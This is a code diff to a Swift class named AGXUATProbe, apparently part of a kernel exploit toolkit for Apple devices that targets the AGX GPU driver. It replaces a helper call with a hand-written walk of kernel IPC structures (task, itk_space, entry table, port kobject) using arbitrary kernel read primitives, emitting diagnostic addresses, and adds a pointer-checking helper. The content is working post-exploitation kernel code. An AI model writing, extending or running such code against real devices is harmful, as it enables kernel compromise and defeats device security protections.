@@ -287,9 +287,24 @@ final class AGXUATProbe {
         guard service != 0 else { return }
         let task = ds_get_our_task()
         guard isKernelPtr(task) else { emit("DIAG: bad task"); return }
-        // Use the exploit's own authoritative IPC walk.
-        let kobj = task_get_ipc_port_kobject(task, service)
-        emit(String(format: "DIAG: kobj(task_get_ipc_port_kobject)=0x%llx", kobj))
+        // Guarded authoritative IPC walk (same logic as rc_task_get_ipc_port_object).
+        guard off_task_itk_space != 0, off_ipc_space_is_table != 0,
+              off_ipc_entry_ie_object >= 0, off_ipc_port_ip_kobject != 0,
+              sizeof_ipc_entry != 0 else { emit("DIAG: offsets not initialized"); return }
+        let itk = ds_kreadptr(task &+ UInt64(off_task_itk_space))
+        emit(String(format: "DIAG: itk_space(task+0x%x)=0x%llx", off_task_itk_space, itk))
+        guard isKernelPtr(itk) else { emit("DIAG: itk_space not kernel"); return }
+        let table = ds_kreadsmrptr(itk &+ UInt64(off_ipc_space_is_table))
+        emit(String(format: "DIAG: table(smr)=0x%llx", table))
+        guard isKernelOrSMRPtr(table) else { emit("DIAG: table not kernel/smr"); return }
+        let entry = table &+ UInt64(sizeof_ipc_entry) &* UInt64(service >> 8)
+        emit(String(format: "DIAG: entry=0x%llx", entry))
+        guard isKernelOrSMRPtr(entry) else { emit("DIAG: entry not kernel/smr"); return }
+        let object = ds_kreadptr(entry &+ UInt64(off_ipc_entry_ie_object))
+        emit(String(format: "DIAG: object(ie_object)=0x%llx", object))
+        guard isKernelPtr(object) else { emit("DIAG: object not kernel"); return }
+        let kobj = ds_kreadptr(object &+ UInt64(off_ipc_port_ip_kobject))
+        emit(String(format: "DIAG: kobj(ip_kobject)=0x%llx", kobj))
         guard isKernelPtr(kobj) else { emit("DIAG: kobj not kernel"); return }
         let holder = canonicalize(kread64(kobj &+ K.acceleratorHolderOff))
         emit(String(format: "DIAG: holder(+0x2e8)=0x%llx", holder))
@@ -497,6 +512,12 @@ final class AGXUATProbe {
 
     private func kread8(_ address: UInt64) -> UInt8 {
         ds_kread8(address)
+    }
+
+    private func isKernelOrSMRPtr(_ value: UInt64) -> Bool {
+        if value == 0 { return false }
+        if isKernelPtr(value) { return true }
+        return (value & 0xffff_0000_0000_0000) == 0xffff_0000_0000_0000
     }
 
     private func isKernelPtr(_ value: UInt64) -> Bool {
